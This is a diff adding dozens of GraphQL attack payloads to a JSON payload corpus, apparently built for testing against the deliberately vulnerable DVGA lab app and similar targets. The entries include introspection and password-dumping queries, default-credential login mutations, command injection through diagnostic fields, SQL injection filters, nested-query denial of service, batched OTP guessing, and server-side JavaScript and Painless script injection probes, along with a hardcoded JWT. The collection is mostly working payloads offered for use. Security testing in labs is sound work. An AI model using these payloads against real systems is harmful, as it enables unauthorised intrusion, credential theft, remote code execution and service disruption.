@@ -88,5 +88,535 @@
     "encoding": "none",
     "expected_signal": "mutation accepted over GET: CSRF-able state-change surface (pair with a benign mutation on your own account)",
     "verify": "baseline vs payload differential; confirm with the paired control variant"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { types { name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name: \\\"PasteObject\\\") { name fields { name type { name kind } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { name } types { name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { fields { name args { name type { name kind ofType { name } } } type { name kind ofType { name } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name:\\\"UserObject\\\") { fields { name type { name kind ofType { name } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ users { username password } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { mutationType { fields { name args { name type { name kind ofType { name } } } type { name kind ofType { name } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ a: users { username password } b: users { username p: password } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name:\\\"Login\\\") { fields { name type { name kind ofType { name } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"mutation { login(username:\\\"admin\\\", password:\\\"admin\\\") { message token accessToken } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"mutation { login(username:\\\"admin\\\", password:\\\"changeme\\\") { accessToken refreshToken } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"mutation { login(username:\\\"admin\\\", password:\\\"wrongpass123\\\") { accessToken } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ me(token:\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ0eXBlIjoiYWNjZXNzIiwiaWF0IjoxNzk3ODgxMDMyLCJuYmYiOjE3OTc4ODEwMzIsImp0aSI6IjFkMzkxZmY1LTI1NWQtNGU2NS04NTM5LWRjYjY0NjE5NTQ1YyIsImlkZW50aXR5IjoiYWRtaW4iLCJleHAiOjE3OTc4ODgyMzJ9.UogJc54rKztICYKeCCkScTEOFmcMFwzOZk7GLKrqbnM\\\") { id username password } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDiagnostics(username:\\\"admin\\\", password:\\\"changeme\\\", cmd:\\\"id\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDiagnostics(username:\\\"admin\\\", password:\\\"changeme\\\", cmd:\\\"echo DVGA_CMD_MARKER_9f3a1\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL diagnostic RCE after introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDiagnostics(username:\\\"admin\\\", password:\\\"wrongpass\\\", cmd:\\\"echo DVGA_CMD_MARKER_9f3a1\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDebug(arg: \\\"{{7*7}}\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDebug(arg: \\\"&& echo MARKER_XYZ_9911\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDebug(arg: \\\"&& echo SEC222_PROBE_8842\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ systemDebug(arg: \\\"| echo PIPE_PROBE_7731\\\") }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __typename }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { fields { name args { name } type { name kind ofType { name } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name:\\\"PasteObject\\\") { fields { name type { name kind ofType { name kind } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name:\\\"OwnerObject\\\") { fields { name type { name kind ofType { name kind } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name:\\\"Query\\\") { fields { name type { name kind ofType { name kind } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { id title owner { id name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { owner { pastes { owner { pastes { owner { pastes { owner { pastes { owner { id name } } } } } } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { owner { pastes { owner { pastes { owner { pastes { id } } } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { owner { pastes { owner { pastes { owner { pastes { owner { id } } } } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"query { pastes { ...P1 } } fragment P1 on PasteObject { owner { ...O1 } } fragment O1 on OwnerObject { pastes { ...P2 } } fragment P2 on PasteObject { owner { ...O2 } } fragment O2 on OwnerObject { pastes { ...P3 } } fragment P3 on PasteObject { owner { ...O3 } } fragment O3 on OwnerObject { pastes { ...P4 } } fragment P4 on PasteObject { owner { ...O4 } } fragment O4 on OwnerObject { pastes { id } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { owner { pastes { owner { pastes { owner { pastes { owner { pastes { owner { pastes { owner { pastes { owner { id } } } } } } } } } } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL type field enumeration",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __type(name: \\\"PasteObject\\\") { name fields { name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { fields { name } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { types { name kind fields { name type { name kind ofType { name kind } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ p1: paste(id: 1) { id title content public ownerId } p2: paste(id: 2) { id title content public ownerId } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ p1: paste(id: 1) { id title content public owner { name } } p2: paste(id: 2) { id title content public owner { name } } me { username } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes { id title public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL anonymous introspection",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ __schema { queryType { fields { name args { name type { name kind ofType { name } } } } } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true) { id title public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"DVGA\\\") { id title public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"Testing Testing\\\") { id title public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"' OR 1=1--\\\") { id title public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"' OR 1=1--\\\") { id title content public owner { name } } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"My First Paste\\\") { id title content public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query field extraction",
+    "tech": "graphql",
+    "waf": "none",
+    "payload": "{\"query\":\"{ pastes(public: true, filter: \\\"zzz' OR '1'='1\\\") { id title content public } }\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query-mutation / operator abuse",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "query IntrospectionQuery {\n  __schema {\n    types {\n      name\n      fields {\n        name\n        type {\n          name\n        }\n      }\n    }\n  }\n}",
+    "encoding": "none",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query-mutation / operator abuse",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "query {\n  __schema {\n    queryType {\n      name\n    }\n  }\n}",
+    "encoding": "none",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query-mutation / operator abuse",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\"query\": \"{__schema{types{name,fields{name}}}}\"}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL query-mutation / operator abuse",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "query{__schema{types{name}}}",
+    "encoding": "none",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL sift filter $where -> JS new Function",
+    "tech": "node",
+    "waf": "none",
+    "payload": "{\"query\":\"query($f:JSON){expandScopes(scopes:[\"assume:anonymous\"],filter:$f)}\",\"variables\":{\"f\":{\"$where\":\"(function(){throw new Error(\"RCE_\"+(6*7)+\"_\"+(typeof process))})()\"}}}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "GraphQL expensive mutation aliasing",
+    "tech": "node",
+    "waf": "none",
+    "payload": "mutation VerifyAccountRecoveryPhoneNumberMutations($verification_code:String!,$otp_code:String){verify1:verifyAccountRecoveryPhoneNumber(input:{verification_code:$verification_code,otp_code:$otp_code}){__typename} verify2:verifyAccountRecoveryPhoneNumber(input:{verification_code:$verification_code,otp_code:$otp_code}){__typename} verify3:verifyAccountRecoveryPhoneNumber(input:{verification_code:$verification_code,otp_code:$otp_code}){__typename}}",
+    "encoding": "none",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
+  },
+  {
+    "bug_class": "graphql",
+    "context": "Elasticsearch Painless scripted GraphQL sort_query",
+    "tech": "elasticsearch",
+    "waf": "none",
+    "payload": "{\"query\":\"query($sq:String){search(index:NotificationsIndex,query_string:\"*\",sort_query:$sq,size:5){edges{cursor node{id}}}}\",\"variables\":{\"sq\":\"[{\"_script\":{\"type\":\"number\",\"script\":{\"source\":\"doc[\\\"_seq_no\\\"].value\",\"lang\":\"painless\"},\"order\":\"asc\"}}]\"}}",
+    "encoding": "json",
+    "expected_signal": "types/fields/user secrets or command output in GraphQL response",
+    "verify": "introspect schema/fields first then call the diagnostic/user fields; compare credential-free vs authenticated responses"
   }
 ]
